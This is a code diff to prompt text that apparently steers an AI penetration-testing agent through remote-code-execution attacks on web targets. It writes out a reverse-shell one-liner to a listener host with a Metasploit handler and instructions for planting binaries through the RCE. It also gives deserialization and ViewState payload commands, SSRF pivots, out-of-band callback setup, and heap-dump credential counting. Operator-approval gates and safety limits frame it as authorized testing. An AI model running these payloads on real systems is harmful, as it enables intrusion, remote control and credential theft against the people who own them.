@@ -102,9 +102,9 @@ Before crafting any payload, pull what recon already discovered:
 
 ```cypher
 MATCH (e:Endpoint) WHERE e.url CONTAINS '<target_host>' RETURN e.url, e.method LIMIT 50
-MATCH (p:Parameter) WHERE p.endpoint CONTAINS '<target_host>' RETURN p.name, p.location, p.endpoint LIMIT 100
-MATCH (t:Technology) WHERE t.host CONTAINS '<target_host>' RETURN t.name, t.version
-MATCH (h:Host {{ip:'<target_ip>'}})-[:RUNS]->(s:Service) RETURN s.port, s.product, s.version
+MATCH (p:Parameter) WHERE p.endpoint_path CONTAINS '<target_host>' RETURN p.name, p.position, p.endpoint_path LIMIT 100
+MATCH (b:BaseURL)-[:USES_TECHNOLOGY]->(t:Technology) WHERE b.url CONTAINS '<target_host>' RETURN t.name, t.version
+MATCH (i:IP {{address:'<target_ip>'}})-[:HAS_PORT]->(p:Port)-[:RUNS_SERVICE]->(s:Service) RETURN p.number, s.name, s.product
 ```
 
 The Technology node is critical -- it tells you which RCE primitive to prioritize:
@@ -442,11 +442,9 @@ When you already have SSRF (or detect it during Step 4 probing), pivot to RCE
 through internal services. Most reliable chains:
 
 ```
-# php-fpm via gopher:// (use Gopherus to build FCGI records)
-kali_shell({{"command": "gopherus --exploit fastcgi /var/www/html/index.php"}})
+# php-fpm via gopher:// (build the FCGI records in Python with execute_code)
 
 # Redis via gopher:// (cron write or RDB module load)
-kali_shell({{"command": "gopherus --exploit redis"}})
 
 # Reach internal Jenkins script console / Spring Actuator /actuator/jolokia or /env
 # /actuator/env (Spring Cloud) -> set spring.cloud.bootstrap.location to attacker URL
@@ -590,7 +588,16 @@ Critical-impact proofs (Level 4). Pick the MINIMUM viable proof; do not chain.
 ```
 
 **Reverse shell (only if explicitly requested by operator):**
-- Generate via `msfvenom` in kali_shell, host via chisel/ngrok if behind NAT
+- In a web RCE you have NO session yet and the target cannot fetch from your sandbox or the
+  chat card, so do not try to stage a binary. Fire a one-line connect-back straight through
+  the RCE and catch it on a matching handler. Take LHOST/LPORT from the "Pre-Configured
+  Payload Settings" block (never a hardcoded port); your tunnel, if any, is RedAmon-managed
+  (do NOT start chisel/ngrok yourself). Example:
+  - handler: `use exploit/multi/handler; set payload cmd/unix/reverse_bash; set LHOST <LHOST>; set LPORT <LPORT>; run -j`
+    (WITH A TUNNEL also `set ReverseListenerBindAddress 127.0.0.1; set ReverseListenerBindPort 4444`).
+  - inject through the RCE: `bash -i >& /dev/tcp/<LHOST>/<LPORT> 0>&1`.
+- If you must drop a real binary (no shell one-liner lands), write it THROUGH the RCE in
+  printf/base64 chunks, then `chmod +x` and run it on the target — never host it for fetch.
 - Use `set ExitOnSession false` so the handler stays available
 - IMMEDIATELY take a screenshot of `id;uname -a;hostname` from the shell, then
   background it. Do NOT explore filesystem or move laterally without authorization.
@@ -645,8 +652,10 @@ blocks inline output, or you want a near-zero-noise oracle. Requires
 
 ### Step 1: Start interactsh-client as a background process
 
+Replace `RUN` with a short random token you pick once for this workflow (for example the output of `openssl rand -hex 4`) and reuse it in every file name: all your chats share your sandbox's `/tmp`, so a fixed name would read another chat's callbacks as this one's.
+
 ```
-kali_shell({"command": "interactsh-client -server oast.fun -json -v > /tmp/interactsh.log 2>&1 & echo $!"})
+kali_shell({"command": "interactsh-client -server oast.fun -json -v > /tmp/interactsh-RUN.log 2>&1 & echo $!"})
 ```
 
 **Save the PID** for later cleanup.
@@ -654,7 +663,7 @@ kali_shell({"command": "interactsh-client -server oast.fun -json -v > /tmp/inter
 ### Step 2: Read the registered callback domain
 
 ```
-kali_shell({"command": "sleep 5 && head -20 /tmp/interactsh.log"})
+kali_shell({"command": "sleep 5 && head -20 /tmp/interactsh-RUN.log"})
 ```
 
 Look for the `.oast.fun` domain (e.g. `abc123xyz.oast.fun`). This is your
@@ -702,7 +711,7 @@ ysoserial URLDNS http://REGISTERED_DOMAIN > /tmp/payload.bin
 ### Step 4: Poll for callbacks
 
 ```
-kali_shell({"command": "tail -50 /tmp/interactsh.log"})
+kali_shell({"command": "tail -50 /tmp/interactsh-RUN.log"})
 ```
 
 JSON lines you will see:
@@ -718,7 +727,7 @@ the subdomain prefix, that's Level 2.
 
 ```
 kali_shell({"command": "kill SAVED_PID"})
-kali_shell({"command": "rm /tmp/interactsh.log /tmp/payload.bin 2>/dev/null"})
+kali_shell({"command": "rm /tmp/interactsh-RUN.log /tmp/payload.bin 2>/dev/null"})
 ```
 """
 
@@ -744,7 +753,7 @@ inject, observe oracle.
 Decode the suspect blob (cookie, header, body field):
 
 ```
-echo "BLOB" | base64 -d | xxd | head -10
+echo "BLOB" | base64 -d | hexdump -C | head -10
 ```
 
 Magic bytes:
@@ -793,16 +802,24 @@ URL-encoding of `+`, `=`, `/`).
 
 ### .NET deserialization
 
-`ysoserial.net` is NOT preinstalled. If `KALI_INSTALL_ENABLED`=True, request install
-via the kali install flow. Otherwise, hand-craft via `execute_code` (PowerShell
-gadget generation in pwsh) or skip in favor of another primitive.
+ViewState: `viewgen` IS preinstalled. Decode with `viewgen --decode`, and when the
+`__VIEWSTATE` is unprotected or you have the machineKey (leaked / default / from a
+`web.config`), forge an exec payload:
+`viewgen --webconfig web.config -m MODIFIER -c "COMMAND"`. A MAC'd/encrypted
+ViewState with an UNKNOWN key is a cryptographic problem, not a deserializer you
+can reach.
 
-`__VIEWSTATE` without MAC -> use ysoserial.net `TextFormattingRunProperties` gadget.
+Non-ViewState BinaryFormatter: `ysoserial.net` is NOT preinstalled. If
+`KALI_INSTALL_ENABLED`=True, request install via the kali install flow. Otherwise
+hand-craft via `execute_code`, or report the confirmed sink and move to another primitive.
 
-### PHP deserialization (manual; phpggc not preinstalled)
+### PHP deserialization (phpggc for framework chains; manual for app-own gadgets)
 
-Hand-craft a payload using `execute_code` (Python harness). Look up the target
-framework's gadget chain (laravel, symfony, magento, wordpress, joomla, drupal):
+`phpggc` IS preinstalled. For a known framework, generate the chain directly:
+`phpggc -l` lists them, `phpggc Laravel/RCE9 system id` emits a raw chain, and
+`phpggc -p phar -pj /tmp/poly.jpg -o /tmp/x.phar Monolog/RCE1 system id` builds a
+PHAR polyglot. When no framework gadget fits, hand-craft against the app's OWN
+class using `execute_code` (Python harness):
 
 ```python
 # example placeholder; replace with the framework-specific gadget chain
@@ -874,11 +891,17 @@ print(payload)
 
 ### Ruby Marshal
 
+`ruby` is preinstalled. Only when `Marshal.load` is reachable from user input.
+
 ```
-kali_shell({"command": "ruby -rerb -e 'puts [Marshal.dump(ERB.new(\\"<%=`id`%>\\"))].pack(\\"m0\\")'"})
+# Rails session cookie: Marshal a session Hash (works on any Ruby), then HMAC-sign with secret_key_base
+kali_shell({"command": "ruby -e 'require \\"base64\\"; puts Base64.strict_encode64(Marshal.dump({\\"user_id\\"=>1}))'"})
 ```
 
-Less common; only when `Marshal.load` is reachable from user input.
+For a `Marshal.load`-to-RCE sink, build a version-appropriate universal gadget
+object-graph (the pure-Ruby chain for the target's Ruby version). Do NOT
+`Marshal.dump(ERB.new(...))` -- modern Ruby refuses to marshal an ERB object
+("singleton class can't be dumped").
 
 ### Cross-format detection probe
 
@@ -1244,4 +1267,81 @@ Container indicators -> attempt:
 
 Document the escape vector found WITHOUT executing it unless `RCE_AGGRESSIVE_PAYLOADS`
 is True.
+"""
+
+
+# Route-exposure parts: they load only when recon's route exposure scan is on
+# (ROUTE_EXPOSURE_ENABLED), after this skill's other parts. The consoles part is
+# a TEMPLATE whose only placeholder is its own status word.
+from .route_exposure_shared import (  # noqa: E402
+    RECORD_CONTRACT as _RECORD_CONTRACT,
+    SAFETY_RULES as _SAFETY_RULES,
+    VALUES_IN_FILES as _VALUES_IN_FILES,
+    candidate_query as _candidate_query,
+    escape as _escape,
+)
+
+RCE_ROUTE_EXPOSURE_CONSOLES = _escape("""
+## DEBUG CONSOLES AND ENDPOINTS RECON FOUND
+
+Recon's route exposure scan proved these by signature (`needs_agent_confirmation=false`).
+Prove each console's real state and each endpoint's exposure, without exploiting it.
+
+Every request to a console or endpoint here is a GET (or the one HEAD the table names):
+the page fetch and, where allowed, the single evaluation. Never send a POST or an
+OPTIONS to any of them, not even to probe which methods it accepts: its method support
+is not part of the proof.
+
+**Pull them:**
+""" + _candidate_query(["debug_console", "debug_endpoint"], pending=False) + """
+
+| Signature | Recipe | Proof | Never |
+| --- | --- | --- | --- |
+| Werkzeug debugger | curl the console page into a file; the script reads `EVALEX` and `EVALEX_TRUSTED` from the page's script block | `EVALEX = true` with `EVALEX_TRUSTED = false` is locked (it asks for a PIN): report "PIN-protected console" (exposed; the exploit is not attempted). Unlocked (EXPLOITATION phase), `EVALEX_TRUSTED = true`: ONE GET `<console URL>?__debugger__=yes&cmd=1%2B1&frm=<frm>&s=<SECRET>` with the page's `frm` and `SECRET`; `cmd` is the bare expression `1+1`, never `print(1+1)` or any other wrapper; its answer contains `2`. `SECRET` is the page's `SECRET = "..."` script variable (beside `EVALEX`, not a form field) and `frm` is `0` on the standalone console; the script reads `SECRET` from the saved file, never prints it, and sends nothing when it is missing | guess or compute a PIN; evaluate anything but `1+1` |
+| Laravel Ignition | `GET /_ignition/health-check` | `"can_execute_commands": true`, plus the Ignition version when shown: "CVE-2021-3129 applicable" | POST `/_ignition/execute-solution`; any log-clear or phar chain |
+| Symfony profiler | `GET /_profiler/latest` into a file | the profiler token page | follow a link to phpinfo with credentials |
+| actuator env | curl `/actuator/env` into a file; the script counts property sources and the keys whose value is not masked (`******`) and looks secret | the counts | POST to `/actuator/env`, `/refresh`, `/restart`, `/shutdown`, or any jolokia URL |
+| actuator heapdump | `HEAD /actuator/heapdump` | 200, octet-stream and a size | GET it, unless heapdump analysis is ENABLED |
+| pprof / server-status | GET the index into a file | the signature | none |
+
+A Werkzeug console's lock is `EVALEX_TRUSTED` and nothing else: `__debugger__`, the
+word "console" and the PIN form's markup appear on unlocked pages too, so none of
+them means locked.
+
+The unlocked console's `1+1` is its proof, and it needs the EXPLOITATION phase: from
+the informational phase, record the other proofs first, then request
+`transition_phase` naming that one request, and send it once the operator approves.
+It is exactly ONE GET: never a POST, an OPTIONS or a retry with other parameters, and
+no method-support probe before or after it. If that one answer does not contain `2`,
+whatever its status, record the console as unlocked with the evaluation unconfirmed and
+stop there: a 400 ends the proof, it never means the request shape needs another try.
+
+Record each with `vulnerability_confirmed` and its id. The `1+1` output is a SEPARATE
+`exploit_success` entry with NO ids. Further exploitation follows this skill's own
+rules above, unchanged.
+
+**Settings for this part:**
+- heapdump analysis: {heapdump_analysis}
+
+When heapdump analysis is DISABLED: HEAD only on `/actuator/heapdump`, never a GET.
+""" + _VALUES_IN_FILES + _RECORD_CONTRACT + _SAFETY_RULES).replace(
+    "{{heapdump_analysis}}", "{heapdump_analysis}")
+
+RCE_HEAPDUMP_ANALYSIS = """
+## ANALYSE AN EXPOSED HEAP DUMP (enabled: switch on, data exfiltration allowed, sensitive data handling above "no access")
+
+EXPLOITATION phase, kali-local. From the informational phase, record the console and
+endpoint proofs first, then request `transition_phase` to exploitation naming this
+step, and run it once the operator approves; do not complete the session with it
+still pending.
+
+1. A job_spawn job, `tool_name: execute_curl`, args
+   `-s -o /tmp/rex-heap-<id>.hprof --max-filesize 536870912 '<url>'` (the 512 MiB cap
+   protects the sandbox). Exactly one GET.
+2. An execute_code script streams the file in chunks (never loading it whole), counts
+   credential shapes (password / secret / token keys, JDBC URLs, AWS-key shapes,
+   bearer tokens), prints the counts by kind only, then `os.remove`s the file and
+   prints the `/tmp` listing filtered to `rex-heap-<id>` to prove the deletion.
+3. Record the counts against the finding's id (`vulnerability_confirmed`); a
+   credential is a separate `credential_found` with NO ids and no value.
 """
